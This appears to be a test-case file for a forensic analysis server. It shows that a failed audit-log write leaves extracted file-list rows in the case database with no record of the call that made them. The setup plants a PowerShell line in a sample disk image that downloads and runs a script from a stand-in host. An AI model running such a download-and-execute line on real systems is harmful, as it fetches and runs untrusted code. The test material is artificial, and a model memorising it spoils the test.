@@ -1,0 +1,106 @@
+# Matrix case P3082-005: an extraction stores its rows first
+# (extract_and_index) and writes the call record afterwards (tool_response,
+# server/helpers.py 347-356), with AuditLog._append raising on a failed write
+# (audit.py 114-122). When only the record write fails, the response is an
+# error but the tsk.filelist rows stay in the case database; the next run_fls
+# sees them and answers "skipped" (sources_already_indexed), so the call that
+# made the rows never appears in the record. submit_finding has the same order
+# (tools/findings.py 345-346, 360-373).
+# The case's audit log is linked in setup to a 16 KiB tmpfs, standing for a
+# record volume apart from the database; a run step fills that volume, as
+# another writer does, and a later run step frees it again. The disk image is
+# a real FAT16 file system made with mkfs.fat and mcopy; fls is the image's
+# own The Sleuth Kit.
+case_id: P3082-005
+problem: P3082
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: side-effect
+level: mcp
+realism: possible
+realism_ko: "기록 파일을 둔 디스크가 다른 작업의 출력으로 잠시 가득 차는 일은 실제로 있다. 기록과 사건 DB가 다른 볼륨에 있거나 남은 공간이 달라 기록 쓰기만 실패하는 경우에 이 상태가 된다."
+coverage: "partial: run_fls is shown; submit_finding follows the same order in the code and is not run here"
+coverage_ko: "`run_fls`만 보였다. `submit_finding`도 코드상 같은 순서지만 이 PoC에서는 돌리지 않았다."
+tmpfs: 16k
+summary: >-
+  When the audit log's volume is full, run_fls fails with "No space left on
+  device" after its tsk.filelist rows are stored; once space is back, run_fls
+  answers "skipped" because the rows exist, list_sources shows them, and the
+  audit log has no run_fls record that made them.
+summary_ko: "기록 파일의 볼륨이 가득 차 있으면 `run_fls`는 `tsk.filelist` 행을 저장한 뒤 \"No space left on device\"로 실패한다. 공간이 돌아온 뒤 다시 부른 `run_fls`는 행이 있다며 `skipped`를 돌려주고, `list_sources`에는 그 행이 있지만 호출 기록에는 그 행을 만든 `run_fls`가 없다."
+symptom_ko: "이 서버는 추출 결과를 저장한 다음 기록을 쓰고, 기록 쓰기가 실패해도 저장한 결과를 되돌리거나 응답에 알리지 않는다. 다음 호출은 그 결과를 이미 있는 것으로 건너뛴다."
+expected_ko: "기록을 쓰지 못하면 저장한 결과를 되돌리거나, 결과가 저장됐지만 기록이 없다는 것을 응답에 밝히고 다음 호출에서 다시 기록해야 한다."
+impact_ko: "모델은 실패한 호출의 결과가 없다고 알지만 그 결과가 근거로 쓰이고, 분석가는 기록에서 `tsk.filelist`가 어느 호출로 생겼는지 되짚을 수 없다."
+setup_ko: "사건 기록 파일을 작은 볼륨에 두고, 디스크 이미지로 사건을 만든 뒤 그 볼륨을 다른 파일로 채운다. 기록 쓰기가 실패하기 시작하면 `run_fls`를 부르고, 공간을 비운 뒤 다시 `run_fls`와 `list_sources`를 부른다."
+setup:
+  - mkdir -p ${EVIDENCE}/disk && dd if=/dev/zero of=${EVIDENCE}/disk/WKS-0142.dd bs=1M count=16 2>/dev/null && mkfs.fat -F 16 -n WKS0142 ${EVIDENCE}/disk/WKS-0142.dd
+  - printf 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.23/a")\r\n' > ${OUTSIDE}/update.ps1 && mmd -i ${EVIDENCE}/disk/WKS-0142.dd ::/Users ::/Users/jlee ::/Users/jlee/AppData ::/Users/jlee/AppData/Local ::/Users/jlee/AppData/Local/Temp && mcopy -i ${EVIDENCE}/disk/WKS-0142.dd ${OUTSIDE}/update.ps1 ::/Users/jlee/AppData/Local/Temp/
+  - ln -s ${FULL}/wks-0142.audit.jsonl ${DB_DIR}/wks-0142.audit.jsonl
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: wks-0142
+  - run: dd if=/dev/zero of=${FULL}/other.out bs=4096 2>&1 | tail -1; df -k ${FULL} | tail -1
+    note_ko: "다른 작업의 출력이 기록 볼륨을 채운다"
+  - tool: list_sources
+    note_ko: "기록 파일의 마지막 페이지가 다 찰 때까지 가벼운 호출을 되풀이한다"
+    poll:
+      until: 'Error executing tool list_sources'
+      timeout_s: 120
+      interval_s: 0.2
+  - tool: run_fls
+    note_ko: "결함 호출: 기록 쓰기가 실패하는 동안의 `run_fls`"
+    args:
+      image_path: ${EVIDENCE}/disk/WKS-0142.dd
+    timeout_s: 300
+  - run: grep -h -o "Errno 28\] No space left on device" server.log ${DB_DIR}/mulder.log | sort | uniq -c
+    note_ko: "서버 로그의 실패 원인"
+  - run: rm ${FULL}/other.out && df -k ${FULL} | tail -1
+    note_ko: "다른 작업의 출력이 지워져 공간이 돌아온다"
+  - tool: run_fls
+    note_ko: "확인 호출: 같은 `run_fls`를 다시 부른다"
+    args:
+      image_path: ${EVIDENCE}/disk/WKS-0142.dd
+    timeout_s: 300
+  - tool: list_sources
+    note_ko: "확인 호출: 사건 DB의 원천"
+  - run: |
+      grep -c '"tool_name":"run_fls"' ${FULL}/wks-0142.audit.jsonl
+      python3 -c 'import json,sys
+      n = bad = 0
+      for l in open(sys.argv[1]):
+          n += 1
+          try:
+              json.loads(l)
+          except ValueError:
+              bad += 1
+      print("lines", n, "unparsable", bad)' ${FULL}/wks-0142.audit.jsonl
+    note_ko: "호출 기록의 `run_fls` 줄 수와 읽을 수 없는 줄 수"
+expect:
+  - step: 3
+    note_ko: "기록 쓰기가 실패하기 시작한다"
+    contains: "Error executing tool list_sources"
+  - step: 4
+    note_ko: "`run_fls`는 실패로 끝나고, 응답에는 결과가 저장됐다는 말이 없다"
+    regex: '^Error executing tool run_fls$'
+  - step: 4
+    is_error: true
+    note_ko: "응답은 오류다"
+  - step: 5
+    note_ko: "실패 원인은 기록 볼륨의 공간 부족이다"
+    contains: "Errno 28] No space left on device"
+  - step: 7
+    note_ko: "다시 부른 `run_fls`는 이미 적재된 `tsk.filelist`가 있다며 건너뛴다"
+    regex: 'skipped[\s\S]*Sources already indexed from prior extraction[\s\S]*tsk\.filelist'
+  - step: 8
+    note_ko: "실패로 끝난 호출이 저장한 `tsk.filelist`가 사건 DB에 있다"
+    regex: '"source_name": "tsk\.filelist"'
+  - step: 9
+    note_ko: "호출 기록의 `run_fls`는 건너뛴 호출 한 줄뿐이다"
+    regex: '^1\n'
+  - file_regex: ${FULL}/wks-0142.audit.jsonl
+    note_ko: "그 `run_fls` 줄은 `skipped` 호출의 것이다(`duration_ms` 0)"
+    pattern: '"tool_name":"run_fls","params":\{[^}]*\},"output_hash":"blake2b:[0-9a-f]+","duration_ms":0\.0,'
